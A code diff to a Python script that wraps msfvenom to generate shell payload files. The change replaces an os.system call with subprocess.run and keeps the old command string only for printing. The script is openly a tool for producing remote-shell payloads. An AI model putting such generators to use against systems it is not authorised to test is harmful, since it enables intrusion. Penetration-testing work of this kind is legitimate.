@@ -122,12 +122,26 @@ else:
     file_format = "exe"
 
 # Build the final msfvenom with the selected operating system, architecture, payload, host, and port and output file.
-command = f"msfvenom -p {operating_system}{architecture}{payload} RHOST={ip} LPORT={port} -f {file_format} > shell.{file_format}"
+command_debug = f"msfvenom -p {operating_system}{architecture}{payload} RHOST={ip} LPORT={port} -f {file_format} > shell.{file_format}"
 
 print("Generating shell...")
 
 # Execute the command to generate the payload file.
-os.system(command)
+command = [
+    "msfvenom",
+    "-p", f"{operating_system}{architecture}{payload}",
+    "RHOST=" + ip,
+    "LPORT=" + str(port),
+    "-f", file_format
+]
+
+with open(f"shell.{file_format}", "wb") as output:
+    subprocess.run(
+        command,
+        stdout=output,
+        stderr=subprocess.PIPE,
+        check=True
+    )
 
 # Show the final command so the user can review or reuse it.
-print(command)
+print(command_debug)
